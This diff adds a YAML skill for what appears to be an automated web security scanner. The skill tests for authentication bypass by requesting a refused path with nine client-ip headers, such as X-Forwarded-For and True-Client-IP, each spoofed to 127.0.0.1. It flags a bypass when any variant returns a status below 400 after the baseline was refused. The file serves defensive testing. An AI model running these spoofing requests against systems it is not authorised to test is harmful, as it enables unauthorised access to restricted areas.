@@ -1,0 +1,91 @@
+# A skill that runs: auth-bypass-client-ip, produced by the skill compiler.
+#
+# The claim this skill can raise is narrow: an allowlist that trusts a client-ip header. A bypass is raised only when a variant answers below 400 where the baseline answered 400 or above, and the finding quotes both exchanges.
+name: auth-bypass-client-ip
+version: 1
+domain: web
+description: Take a path the server refuses and ask for it again with each client-ip header an infrastructure
+  layer reads, every one pointing at loopback. Compare each answer with the baseline.
+inputs:
+- name: target
+  kind: url
+  required: true
+  help: the site root, for example https://host
+- name: path
+  kind: path
+  required: false
+  default: ''
+  help: the path the server refuses, for example /admin
+steps:
+- id: baseline
+  tool: http
+  args:
+    url: '{target}{path}'
+- id: xff
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      X-Forwarded-For: 127.0.0.1
+- id: real-ip
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      X-Real-IP: 127.0.0.1
+- id: client-ip
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      Client-IP: 127.0.0.1
+- id: true-client-ip
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      True-Client-IP: 127.0.0.1
+- id: cf-connecting-ip
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      CF-Connecting-IP: 127.0.0.1
+- id: x-client-ip
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      X-Client-IP: 127.0.0.1
+- id: x-originating-ip
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      X-Originating-IP: 127.0.0.1
+- id: x-remote-ip
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      X-Remote-IP: 127.0.0.1
+- id: x-remote-addr
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      X-Remote-Addr: 127.0.0.1
+proof:
+  kind: records
+  record_kind: http
+  min: 2
+allowed_tools:
+- http
+rule:
+  kind: status_bypass
+  baseline: baseline
+  check_id: web-auth-bypass-client-ip
+  severity: high
+notes: 'The claim this skill can raise is narrow: an allowlist that trusts a client-ip header. A bypass
+  is raised only when a variant answers below 400 where the baseline answered 400 or above, and the finding
+  quotes both exchanges.'
